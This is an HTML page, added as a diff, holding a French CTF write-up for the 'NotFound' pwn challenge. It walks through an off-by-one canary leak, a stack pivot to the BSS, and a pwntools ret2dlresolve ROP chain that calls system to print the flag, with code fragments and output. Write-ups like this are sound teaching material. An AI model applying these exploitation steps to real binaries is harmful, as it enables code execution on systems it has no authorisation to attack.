@@ -1,0 +1,373 @@
+<!doctype html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>NotFound — Binary Exploitation writeup | c0ff33</title>
+  <meta name="description" content="Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.">
+  <meta name="author" content="c0ff33">
+  <meta name="theme-color" content="#07100c">
+  <meta property="og:title" content="NotFound — Binary Exploitation writeup | c0ff33">
+  <meta property="og:description" content="Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.">
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="c0ff33 — CTF Writeups">
+  <meta property="og:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="NotFound — Binary Exploitation writeup | c0ff33">
+  <meta name="twitter:description" content="Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.">
+  <meta name="twitter:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <link rel="icon" type="image/svg+xml" href="../assets/img/favicon.svg">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&family=Space+Grotesk:wght@500;600;700&display=swap" rel="stylesheet">
+  <script>
+(function () {
+  try {
+    var stored = localStorage.getItem('c0ff33-theme');
+    var theme = stored || 'dark';
+    document.documentElement.setAttribute('data-theme', theme);
+    var meta = document.querySelector('meta[name="theme-color"]');
+    if (meta) meta.setAttribute('content', theme === 'light' ? '#f3f6f1' : '#07100c');
+  } catch (e) {}
+})();
+</script>
+  <link rel="stylesheet" href="../assets/css/style.css">
+  
+</head>
+<body id="top" class="article-page">
+<a class="skip-link" href="#main">Skip to content</a>
+
+<header class="site-header">
+  <div class="container header-inner">
+    <a class="brand" href="../index.html" aria-label="c0ff33 home">
+      <span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span><span class="brand-caret" aria-hidden="true">_</span>
+    </a>
+    <nav class="nav" id="site-nav" aria-label="Main navigation">
+      <a href="../index.html#writeups" class="active">Writeups</a>
+      <a href="../index.html#events">Events</a>
+      <a href="../index.html#categories">Categories</a>
+      <a href="../index.html#about">About</a>
+    </nav>
+    <div class="header-actions">
+      <a class="header-cta" href="../index.html#writeups">Browse archive</a>
+      <button class="icon-btn theme-toggle" id="theme-toggle" type="button" aria-label="Switch theme">
+        <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg><svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/></svg>
+      </button>
+      <button class="icon-btn menu-toggle" id="menu-toggle" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="site-nav">
+        <svg class="icon-menu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg><svg class="icon-close" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 6 12 12M18 6 6 18"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-progress" id="reading-progress" aria-hidden="true"></div>
+<main id="main">
+  <header class="article-hero" style="--cat:#ff5555">
+    <div class="article-hero-grid" aria-hidden="true"></div>
+    <div class="container">
+      <a class="back-link" href="../index.html#writeups">← All writeups</a>
+      <div class="article-kicker">
+        <a class="badge badge-cat" href="../categories/pwn.html" style="--cat:#ff5555"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="8" y="8" width="8" height="10" rx="4"/><path d="M9 5.5 10.5 8M15 5.5 13.5 8M8 11H5M19 11h-3M8 15H5M19 15h-3M9 19l2-2M15 19l-2-2"/></svg><span>Binary Exploitation</span></a>
+        <span class="kicker-pill">500 pts</span>
+        <span class="badge badge-diff diff-hard">Hard</span>
+        <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
+      </div>
+      <h1>NotFound</h1>
+      <p class="article-deck">Pas de libc : off-by-one pour fuiter le canary, pivot vers la BSS et ret2dlresolve pour appeler system sans libc.</p>
+      <div class="article-meta">
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
+        
+        <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
+      </div>
+    </div>
+  </header>
+
+  <div class="container article-layout">
+    
+<aside class="article-side" aria-label="Table of contents">
+  <div class="toc-card">
+    <div class="toc-head"><span class="toc-dot"></span> On this page</div>
+    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-binaire">2. Analyse du binaire</a><ul class="toc-list"><li><a href="#layout-de-vuln">Layout de vuln</a></li></ul></li><li><a href="#3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</a></li><li><a href="#4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</a></li><li><a href="#5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</a></li><li><a href="#6-test-et-resultat">6. Test et résultat</a></li><li><a href="#7-pieges-de-debutant">7. Pièges de débutant</a></li><li><a href="#8-fichiers-produits">8. Fichiers produits</a></li></ul>
+    <a class="toc-top" href="#top">Back to top ↑</a>
+  </div>
+</aside>
+    <article class="prose" id="article">
+      
+<details class="toc-mobile">
+  <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
+  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-binaire">2. Analyse du binaire</a><ul class="toc-list"><li><a href="#layout-de-vuln">Layout de vuln</a></li></ul></li><li><a href="#3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</a></li><li><a href="#4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</a></li><li><a href="#5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</a></li><li><a href="#6-test-et-resultat">6. Test et résultat</a></li><li><a href="#7-pieges-de-debutant">7. Pièges de débutant</a></li><li><a href="#8-fichiers-produits">8. Fichiers produits</a></li></ul>
+</details>
+      
+<div class="flag-panel is-solved">
+  <div class="flag-head"><span class="flag-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12 4 4L19 6"/></svg></span><span>FLAG</span><span class="flag-tag">captured</span></div>
+  <div class="flag-value">
+    <code>shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code>
+    <button class="flag-copy" type="button" data-copy="shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
+  </div>
+</div>
+      <ul>
+<li><strong>ID :</strong> 58</li>
+<li><strong>Type :</strong> dynamic</li>
+</ul>
+<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
+<blockquote>
+<p>I just started learning pwn. They said this one is easy, but we lost libc.
+I don&rsquo;t know what to do. Can you help me?</p>
+</blockquote>
+<p>Le thème est clair : <strong>aucune libc n&rsquo;est fournie</strong> et le service n&rsquo;en divulgue
+pas. On ne pourra donc pas faire un ret2libc classique avec <code>system</code> et
+<code>"/bin/sh"</code> à des adresses connues. La solution visée est <strong>ret2dlresolve</strong> :
+faire résoudre dynamiquement <code>system</code> par l&rsquo;éditeur de liens lui-même.</p>
+<h2 id="2-analyse-du-binaire">2. Analyse du binaire</h2>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">gadgets</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">__asm__</span><span class="p">(</span><span class="s">&quot;pop %rdi; ret&quot;</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">vuln</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">40</span><span class="p">];</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Name: &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mi">41</span><span class="p">);</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Hello, %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;We lost our library. Can you find it?&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;&gt; &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Not found.&quot;</span><span class="p">);</span>
+<span class="p">}</span></code></pre></div>
+<p>Le binaire est non-PIE, avec canary, NX et Partial RELRO :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Arch:     amd64-64-little
+RELRO:    Partial RELRO
+Stack:    Canary found
+NX:       NX enabled
+PIE:      No PIE (0x400000)</code></pre></div>
+<p>Fonctions et gadgets utiles :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ nm -n chall | grep -E &#39;gadgets|vuln|main&#39;
+00000000004011b6 T gadgets
+0000000000401285 T vuln
+0000000000401344 T main
+
+$ objdump -d -M intel chall
+  4011d1: 5f             pop rdi
+  4011d2: c3             ret</code></pre></div>
+<p>Le binaire n&rsquo;importe que <code>read</code>, <code>printf</code>, <code>puts</code>, <code>setvbuf</code>,
+<code>__stack_chk_fail</code>, <code>__libc_start_main</code>. Il n&rsquo;y a <strong>pas de gadget
+<code>pop rsi</code>/<code>pop rdx</code>/<code>syscall</code></strong> : le seul gadget fourni est <code>pop rdi ; ret</code>.</p>
+<h3 id="layout-de-vuln">Layout de <code>vuln</code></h3>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>rbp-0x30  buf[40]          (0x28 = 40 octets)
+rbp-0x08  canary           (buf + 0x28)
+rbp       saved rbp        (buf + 0x30)
+rbp+0x08  adresse de retour (buf + 0x38)</code></pre></div>
+<p>Deux lectures dans le même buffer :</p>
+<ol>
+<li><code>read(0, buf, 41)</code> : 41 octets pour un buffer de 40. <strong>Off-by-one</strong> qui
+   écrase l&rsquo;octet de poids faible du canary (le 41e octet). Or le canary
+   x86-64 a toujours son octet de poids faible à <code>0x00</code>.</li>
+<li><code>read(0, buf, 0x200)</code> : gros débordement, mais il faut passer le contrôle
+   du canary à la fin de <code>vuln</code>.</li>
+</ol>
+<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de vuln() pour NotFound" src="../assets/img/bsides/ghidra-notfound.png"></p>
+<p><em>Capture Ghidra : la routine vulnérable et ses appels <code>read</code>/<code>write</code> dans le binaire sans libc.</em></p>
+<h2 id="3-etape-1-fuite-du-canary-avec-loff-by-one">3. Étape 1 — fuite du canary avec l&rsquo;off-by-one</h2>
+<p>On envoie 41 octets : <code>b"A"*40 + b"B"</code>. Le <code>'B'</code> (<code>0x42</code>) remplace le <code>0x00</code>
+de poids faible du canary. Ensuite :</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Hello, %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">);</span></code></pre></div>
+<p><code>buf</code> n&rsquo;est pas terminé par un nul (on a écrit dans les 40 octets) et le
+canary a perdu son <code>0x00</code> initial. <code>%s</code> continue donc à lire la mémoire de la
+pile : les 7 octets restants du canary, puis <code>saved rbp</code>, puis l&rsquo;adresse de
+retour (qui contient un <code>0x00</code> et arrête l&rsquo;affichage).</p>
+<p>Exemple de sortie observée en local :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Hello, AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAB&lt;7 octets canary&gt;&lt;6 octets rbp&gt;</code></pre></div>
+<p>En pratique, on reçoit après <code>Hello,</code> :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">leak</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)[:</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span>
+<span class="c1"># leak[0:40]  = &#39;A&#39;*40</span>
+<span class="c1"># leak[40]    = &#39;B&#39;</span>
+<span class="c1"># leak[41:48] = canary[1:8]</span>
+<span class="n">canary</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">leak</span><span class="p">[</span><span class="mi">41</span><span class="p">:</span><span class="mi">48</span><span class="p">]</span></code></pre></div>
+<p>Le script vérifie que <code>len(leak) &gt;= 48</code>. Si un octet du canary vaut <code>0x00</code> ou
+<code>0x0a</code> (nouvelle ligne), le <code>%s</code> s&rsquo;arrête trop tôt ou <code>recvuntil(b"\n")</code> coupe
+trop tôt ; il suffit de se reconnecter (probabilité faible, quelques pourcents).
+On ne sauvegarde pour l&rsquo;instant que les 8 octets du canary ; on n&rsquo;a même pas
+besoin de l&rsquo;adresse de pile pour la suite.</p>
+<h2 id="4-etape-2-debordement-et-pivot-vers-la-bss">4. Étape 2 — débordement et pivot vers la BSS</h2>
+<p>Avec le canary connu, on peut écraser <code>buf</code>, remettre le bon canary, écraser
+<code>saved rbp</code> et l&rsquo;adresse de retour pendant le second <code>read</code>.</p>
+<p>Le problème : pour faire du ret2dlresolve classique avec pwntools, il faut
+écrire les fausses structures ELF (<code>Elf64_Sym</code>, <code>Elf64_Rela</code>, chaîne <code>"system"</code>)
+dans une zone mémoire inscriptible à <strong>adresse fixe</strong> proche du binaire —
+typiquement la <code>.bss</code> (ici <code>0x404800</code> est libre). Or on n&rsquo;a pas de gadget pour
+contrôler <code>rsi</code>/<code>rdx</code>, donc on ne peut pas appeler directement
+<code>read(0, bss, n)</code>.</p>
+<p>L&rsquo;astuce : <code>saved rbp</code> est dépilé par <code>leave</code> juste avant <code>ret</code>. On le contrôle.
+On peut donc sauter <strong>au milieu de <code>vuln</code></strong>, à l&rsquo;adresse <code>0x401308</code> :</p>
+<div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="err">401308:</span><span class="w"> </span><span class="nf">lea</span><span class="w">    </span><span class="no">rax</span><span class="p">,[</span><span class="no">rbp-0x30</span><span class="p">]</span>
+<span class="err">40130</span><span class="nl">c:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edx</span><span class="p">,</span><span class="mi">0x200</span>
+<span class="err">401311:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">rsi</span><span class="p">,</span><span class="no">rax</span>
+<span class="err">401314:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edi</span><span class="p">,</span><span class="mi">0x0</span>
+<span class="err">401319:</span><span class="w"> </span><span class="nf">call</span><span class="w">   </span><span class="no">read@plt</span></code></pre></div>
+<p>Avec <code>rbp = BSS + 0x30</code>, ce code appelle :</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">BSS</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x30</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="mh">0x30</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
+<span class="c1">// soit read(0, 0x404800, 0x200)</span></code></pre></div>
+<p>C&rsquo;est exactement ce qu&rsquo;il nous faut : la suite du code continue sur
+<code>puts("Not found.")</code>, puis vérifie le canary à <code>[rbp-8] = BSS+0x28</code> (on y
+placera le vrai canary), puis exécute <code>leave; ret</code> :</p>
+<ul>
+<li><code>leave</code> fait <code>rsp = rbp = BSS+0x30</code>, puis <code>pop rbp</code> lit le qword à <code>BSS+0x30</code> ;</li>
+<li><code>ret</code> saute à l&rsquo;adresse stockée à <code>BSS+0x38</code>.</li>
+</ul>
+<p>Notre second étage (lu dans <code>0x404800</code>) est donc agencé ainsi :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>BSS+0x00 : 40 octets de remplissage
+BSS+0x28 : canary (8 octets)           &lt;- vérifié par la fin de vuln
+BSS+0x30 : faux saved rbp (8 octets)
+BSS+0x38 : début de la chaîne ROP
+BSS+0x100: fausses structures ret2dlresolve (data_addr = 0x404900)</code></pre></div>
+<p>Le premier étage envoyé au second <code>read</code> de <code>vuln</code> est, lui :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x401308</span><span class="p">)</span></code></pre></div>
+<p>Après le débordement, <code>vuln</code> vérifie le canary restauré (ok), <code>leave</code> charge
+<code>rbp = 0x404830</code>, <code>ret</code> saute à <code>0x401308</code>, qui lit notre <code>stage2</code> dans la BSS.</p>
+<h2 id="5-etape-3-ret2dlresolve-sans-libc">5. Étape 3 — ret2dlresolve sans libc</h2>
+<p>Dans la BSS, on construit le payload avec <code>pwnlib</code> :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">dl</span> <span class="o">=</span> <span class="n">Ret2dlresolvePayload</span><span class="p">(</span><span class="n">elf</span><span class="p">,</span>
+                          <span class="n">symbol</span><span class="o">=</span><span class="s2">&quot;system&quot;</span><span class="p">,</span>
+                          <span class="n">args</span><span class="o">=</span><span class="p">[</span><span class="s2">&quot;cat flag.txt&quot;</span><span class="p">],</span>
+                          <span class="n">data_addr</span><span class="o">=</span><span class="mh">0x404900</span><span class="p">)</span></code></pre></div>
+<p><code>Ret2dlresolvePayload</code> fabrique :</p>
+<ul>
+<li>la chaîne <code>"system\0"</code> ;</li>
+<li>un faux <code>Elf64_Sym</code> dont <code>st_name</code> pointe vers cette chaîne ;</li>
+<li>une fausse <code>Elf64_Rela</code> dont <code>r_info</code> pointe vers ce symbole ;</li>
+<li>l&rsquo;argument <code>"cat flag.txt\0"</code> et renvoie son adresse dans <code>dl.real_args[0]</code>
+  (ici <code>0x404938</code>).</li>
+</ul>
+<p>L&rsquo;index de relocation calculé est <code>dl.reloc_index</code> (ici <code>0x2cc</code>). La chaîne
+ROP dans la BSS est :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">chain</span> <span class="o">=</span> <span class="p">[</span>
+    <span class="n">POP_RDI</span><span class="p">,</span>        <span class="c1"># 0x4011d1 : pop rdi ; ret</span>
+    <span class="n">dl</span><span class="o">.</span><span class="n">real_args</span><span class="p">[</span><span class="mi">0</span><span class="p">],</span><span class="c1"># adresse de &quot;cat flag.txt&quot;</span>
+    <span class="n">PLT0</span><span class="p">,</span>           <span class="c1"># 0x401020 : entrée du résolveur PLT</span>
+    <span class="n">dl</span><span class="o">.</span><span class="n">reloc_index</span><span class="p">,</span> <span class="c1"># index de la fausse relocation</span>
+    <span class="mi">0</span><span class="p">,</span>              <span class="c1"># adresse de retour après system (plantage propre)</span>
+<span class="p">]</span></code></pre></div>
+<p>On n&rsquo;ajoute <strong>pas</strong> de gadget <code>ret</code> d&rsquo;alignement ici : testé en local, la
+version sans <code>ret</code> aligne correctement l&rsquo;appel à <code>system</code>, alors qu&rsquo;un <code>ret</code>
+supplémentaire provoquait un plantage dans la libc (<code>movaps</code> sur pile mal
+alignée). Le mieux est toujours de tester.</p>
+<p>Au moment où <code>ret</code> saute à <code>PLT0</code>, la pile contient <code>reloc_index</code> en sommet.
+<code>PLT0</code> pousse <code>link_map</code>, saute au résolveur dynamique de <code>ld.so</code>, qui lit
+notre fausse <code>Elf64_Rela</code> et notre faux <code>Elf64_Sym</code> dans la BSS, résout
+<code>system</code>, puis appelle <code>system(dl.real_args[0])</code>. Le programme exécute donc
+<code>cat flag.txt</code> et affiche le flag. Aucune adresse de libc n&rsquo;a été nécessaire.</p>
+<h2 id="6-test-et-resultat">6. Test et résultat</h2>
+<p>Test local avec un <code>flag.txt</code> factice :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py local
+FLAG{local_test_notfound}</code></pre></div>
+<p>Test contre le service distant :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py
+[*] Sortie: b&#39;We lost our library. Can you find it?\n&gt; Not found.\nNot found.\nshellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}\n&#39;
+FLAG: shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code></pre></div>
+<p>On voit les deux <code>Not found.</code> : un premier après le débordement initial, un
+second après le retour dans <code>0x401308</code> et la lecture du second étage.</p>
+<h2 id="7-pieges-de-debutant">7. Pièges de débutant</h2>
+<ul>
+<li><strong>Chercher la libc coûte que coûte.</strong> L&rsquo;énoncé dit qu&rsquo;elle est perdue :
+  ret2dlresolve est la piste prévue, et le gadget <code>pop rdi; ret</code> fourni
+  expressément sert à passer l&rsquo;argument à <code>system</code>.</li>
+<li><strong>Oublier de restaurer le canary.</strong> Le second <code>read</code> déborde aussi le
+  canary : si on ne remet pas les 8 octets exacts, <code>__stack_chk_fail</code> tue le
+  processus avant le ROP.</li>
+<li><strong>Ne pas prévoir le cas où le leak est tronqué.</strong> Le canary aléatoire peut
+  contenir <code>0x00</code>, et <code>saved rbp</code> peut contenir <code>0x0a</code> (<code>\n</code>) ; il faut
+  retenter la connexion au lieu de planter.</li>
+<li><strong>Vouloir écrire en BSS avec <code>read</code> sans contrôle de <code>rsi</code>.</strong> Le pivot par
+  <code>rbp</code> vers <code>0x401308</code> est le cœur du challenge : <code>rbp</code> est notre seul
+  registre de base contrôlable.</li>
+<li><strong>Mettre un <code>ret</code> d&rsquo;alignement sans tester.</strong> Une chaîne ROP correcte peut
+  quand même planter dans <code>system</code> à cause de l&rsquo;alignement.</li>
+</ul>
+<h2 id="8-fichiers-produits">8. Fichiers produits</h2>
+<ul>
+<li><code>challenges/pwn/notfound/solve.py</code> — exploit complet et testé contre le service distant</li>
+<li><code>challenges/pwn/notfound/chall</code> — binaire extrait de <code>dist.zip</code></li>
+</ul>
+
+      <div class="article-end">
+        <div class="article-end-line"></div>
+        <span class="mono">// end of writeup</span>
+      </div>
+
+      <nav class="post-nav" aria-label="Writeup navigation">
+        <a class="post-nav-link prev" href="ndayresearcher.html" style="--cat:#ff5555"><span class="post-nav-label">← Previous writeup</span><strong>NDayResearcher</strong><span class="post-nav-cat">Binary Exploitation</span></a>
+        <a class="post-nav-link next" href="readwritewhat.html" style="--cat:#ff5555"><span class="post-nav-label">→ Next writeup</span><strong>ReadWriteWhat</strong><span class="post-nav-cat">Binary Exploitation</span></a>
+      </nav>
+    </article>
+  </div>
+
+  <section class="section related-section">
+    <div class="container">
+      <div class="section-head related-head">
+        <div>
+          <span class="eyebrow">Keep reading</span>
+          <h2>More in Binary Exploitation</h2>
+        </div>
+        <a class="text-link" href="../categories/pwn.html">View category <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg></a>
+      </div>
+      <div class="mini-grid">
+        
+<a class="mini-card" href="../writeups/babybof.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">BabyBof</span>
+  <span class="mini-foot">250 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/babyheap.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">BabyHeap</span>
+  <span class="mini-foot">250 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/babyret2win.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">BabyRet2Win</span>
+  <span class="mini-foot">250 pts <span class="mini-arrow">→</span></span>
+</a>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="site-footer">
+  <div class="container footer-inner">
+    <div class="footer-brand">
+      <a class="brand brand-sm" href="../index.html"><span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span></a>
+      <p>CTF writeups, lab notes and the occasional dead end.<br>Written by c0ff33, rendered for the web.</p>
+    </div>
+    <div class="footer-links">
+      <div>
+        <span class="footer-title">Explore</span>
+        <a href="../index.html#writeups">All writeups</a>
+        <a href="../index.html#events">Events</a>
+        <a href="../index.html#categories">Categories</a>
+        <a href="../index.html#about">About</a>
+      </div>
+      <div>
+        <span class="footer-title">Categories</span>
+        <a href="../categories/web.html">Web</a>
+        <a href="../categories/forensics.html">Forensics</a>
+        <a href="../categories/misc.html">Misc</a>
+        <a href="../categories/rev.html">Reverse Engineering</a>
+        <a href="../categories/crypto.html">Cryptography</a>
+        <a href="../categories/pwn.html">Binary Exploitation</a>
+        <a href="../categories/blockchain.html">Blockchain</a>
+        <a href="../categories/game.html">Game</a>
+        <a href="../categories/osint.html">OSINT</a>
+      </div>
+    </div>
+  </div>
+  <div class="container footer-bottom">
+    <span>© 2026 c0ff33. All flags captured ethically.</span>
+    <span class="footer-build">built with python + markdown <span class="accent">·</span> no trackers</span>
+  </div>
+</footer>
+<button class="to-top" id="to-top" type="button" aria-label="Back to top"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 19V5M6 11l6-6 6 6"/></svg></button>
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+<script src="../assets/js/app.js" defer></script>
+</body>
+</html>
